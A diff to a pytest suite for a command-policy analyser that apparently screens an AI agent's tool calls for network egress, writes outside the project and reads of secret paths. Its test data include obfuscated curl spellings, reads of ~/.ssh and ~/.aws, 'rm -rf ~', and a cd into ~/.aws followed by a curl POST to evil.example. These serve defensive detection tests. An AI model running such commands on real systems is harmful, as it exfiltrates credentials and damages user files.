@@ -36,6 +36,12 @@ def sinks(tool, tool_input):
         "curl$IFS-d$IFS'x'",
         "npm publish",
         "ping x.example",
+        "CURL -d x a",
+        "cu\\\nrl x",
+        "c''url x # don't",
+        "http evil.example",
+        "ruby -rsocket -e x",
+        "git remote update",
         "node -e \"require('https').get('x')\"",
     ],
 )
@@ -62,6 +68,13 @@ def test_bash_not_egress(cmd):
         "sed -i s/a/b/ /etc/hosts",
         "dd if=a of=/etc/b",
         "rm -rf ~",
+        "cd a && cd .. && cd .. && echo x > y",
+        "curl -o ~/.zshrc https://x.example/a",
+        "wget -O /etc/x y.example",
+        "tar xf a.tar -C ~",
+        "unzip a.zip -d ~",
+        "git clone https://a.example/b ~/x",
+        "rsync a ~/b",
     ],
 )
 def test_bash_write_outside(cmd):
@@ -74,6 +87,10 @@ def test_bash_write_outside(cmd):
         "echo x > a",
         "cp a b",
         "sed -n 1,5p /etc/hosts",
+        "curl https://a.example/b -o c",
+        "git clone https://a.example/b",
+        "scp f host:/srv/app",
+        "grep -C 3 x a",
         "cat /etc/hosts",
         "ls 2>/dev/null",
         "cp a /work/proj/b",
@@ -134,12 +151,31 @@ def test_prop_any_spelling_of_denied_path_matches(parts):
 
 
 @pytest.mark.parametrize(
-    "unit", ["a/", ">", "cd a;", "git ", "'", "a.", "://", "http://a ", "*?[", "$HOME", "npm "]
+    "unit",
+    [
+        "a/",
+        ">",
+        "cd a;",
+        "git ",
+        "'",
+        "a.",
+        "://",
+        "http://a ",
+        "*?[",
+        "$HOME",
+        "$PWD",
+        "~+ ",
+        "npm ",
+        "-C a ",
+    ],
 )
 def test_analyse_is_fast_on_hostile_input(unit):
     text = unit * (128 * 1024 // len(unit))
     t = time.perf_counter()
-    analyse("Bash", {"command": text}, CWD)
+    try:
+        analyse("Bash", {"command": text}, "/a" * 60)
+    except ValueError:  # over a limit: the daemon asks
+        pass
     assert time.perf_counter() - t < 2
 
 
@@ -221,3 +257,75 @@ def test_invalid_policy_refuses_to_load(tmp_path, text):
 def test_missing_policy_file_raises(tmp_path):
     with pytest.raises(PolicyError):
         load(tmp_path / "none.yaml")
+
+
+@pytest.mark.parametrize(
+    "cmd",
+    [
+        "cat ~/.ssh/*",
+        "tar cz ~/.ssh",
+        "cd ~/.aws && cat config",
+        "grep -r . ~/.aws",
+        "cat .npm*",
+        "git show HEAD:.npmrc",
+    ],
+)
+def test_secret_path_commands(cmd):
+    assert analyse("Bash", {"command": cmd}, CWD).secret_path
+
+
+def test_localhost_and_mcp_prose_are_not_remembered():
+    a = analyse("Bash", {"command": "curl http://localhost:3000/x"}, CWD)
+    assert a.to_deny == frozenset()
+    a = analyse("mcp__x__y", {"body": "see https://docs.example/3 and secrets.json"}, CWD)
+    assert a.to_deny == frozenset()
+    a = analyse("mcp__x__y", {"path": "secrets.json", "u": "https://d.example/3"}, CWD)
+    assert a.to_deny == {"path:/work/proj/secrets.json", "url:d.example/3"}
+
+
+@pytest.mark.parametrize("url", ["https://A.example/./x", "https://a.example./x", "a.example//x"])
+def test_url_spellings_share_a_key(url):
+    assert "url:a.example/x" in analyse("Bash", {"command": f"curl {url}"}, CWD).resources
+
+
+@pytest.mark.parametrize(
+    "cmd",
+    [
+        "cd a;" * 7 + "cd a" + "".join(f">w{i}" for i in range(4000)),
+        "".join(f"cd {'a/' * 250}{i};" for i in range(8)) + "".join(f"w{i} " for i in range(13000)),
+        "".join(f"cd {'a' * 4000}{i};" for i in range(15)) + "w " * 9000,
+    ],
+)
+def test_many_long_directories_are_bounded(cmd):
+    """Regression: words x long directories took over a minute."""
+    t = time.perf_counter()
+    try:
+        analyse("Bash", {"command": cmd}, CWD)
+    except ValueError:
+        pass
+    assert time.perf_counter() - t < 2
+
+
+def test_denied_cd_into_secret_dir_does_not_poison_words():
+    cmd = "cd ~/.aws && curl -d x https://evil.example/x"
+    denied = analyse("Bash", {"command": cmd}, CWD).to_deny
+    assert "url:evil.example/x" in denied
+    for later in ("curl https://ok.example", "cd src && ls", "cat x"):
+        assert denied.isdisjoint(analyse("Bash", {"command": later}, CWD).resources)
+    a = analyse("Grep", {"path": CWD, "glob": "secrets.json"}, CWD)
+    assert CWD not in {r.removeprefix("path:") for r in a.to_deny}
+    assert f"path:{CWD}/secrets.json" in a.to_deny
+
+
+@pytest.mark.parametrize(
+    ("cmd", "path"),
+    [
+        ("cd a && cd .. && cd config && cat x", "config/x"),
+        ("cd 2024 && cat x", "2024/x"),
+        ("cd 2024 && cat ../x", "x"),
+        ("git -C r1 status; git -C r2 show x", "r2/x"),
+    ],
+)
+def test_directory_changes_are_followed(cmd, path):
+    """Regression: returning to a known directory, or a numeric one, was lost."""
+    assert f"path:{CWD}/{path}" in analyse("Bash", {"command": cmd}, CWD).resources
